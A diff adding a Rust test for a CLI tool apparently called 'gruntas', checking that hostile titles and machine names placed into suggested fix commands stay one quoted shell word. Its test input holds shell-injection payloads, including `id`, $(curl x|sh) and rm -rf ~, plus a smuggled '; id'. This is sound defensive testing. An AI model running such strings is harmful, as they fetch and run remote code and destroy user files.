@@ -29,3 +29,46 @@ fn d18_every_failure_is_a_problem_with_one_fix_that_passes_the_lint() {
         println!("{human}\n");
     }
 }
+
+/// `s` read as one POSIX shell word made only of single-quoted runs and
+/// backslash-escaped characters: None when anything in it is unquoted
+/// (a space, `$`, a backtick, `;`, a `"`), which the shell would act on.
+fn one_quoted_word(s: &str) -> Option<String> {
+    let (mut word, mut chars) = (String::new(), s.chars());
+    while let Some(c) = chars.next() {
+        match c {
+            '\'' => loop {
+                match chars.next()? {
+                    '\'' => break,
+                    q => word.push(q),
+                }
+            },
+            '\\' => word.push(chars.next()?),
+            _ => return None,
+        }
+    }
+    Some(word)
+}
+
+/// A title, sentence or machine name that came from someone else rides in
+/// a fix as one quoted shell word: run as it is, the shell hands it over
+/// as typed and runs nothing of its own, and the screen still has exactly
+/// one fix.
+#[test]
+fn d18_a_hostile_title_in_a_fix_runs_nothing() {
+    let hostile = "fix \"x\" `id` $(curl x|sh); rm -rf ~ 'y'";
+    for (r, prefix, word) in [
+        (failure::crashed(hostile), "gruntas sessions attach ", hostile),
+        (failure::at_cap(failure::CHAT_STARTS_A_DAY, hostile), "gruntas sessions new ", hostile),
+        (failure::assistant_asleep("my mac; id"), "gruntas machines wake ", "my mac; id"),
+    ] {
+        let p = problem(&r);
+        let command = p.fix_command().unwrap();
+        let tail = command.strip_prefix(prefix).unwrap_or_else(|| panic!("{command}"));
+        assert_eq!(one_quoted_word(tail).as_deref(), Some(word), "one quoted word, as typed: {command}");
+        // The person's text is theirs: the lint holds the catalog's own
+        // copy (above), not what a title says.
+        assert_eq!(p.human(false).iter().filter(|l| l.contains('→')).count(), 1, "one fix");
+    }
+    assert_eq!(one_quoted_word("'a'b"), None, "the decoder refuses what is unquoted");
+}
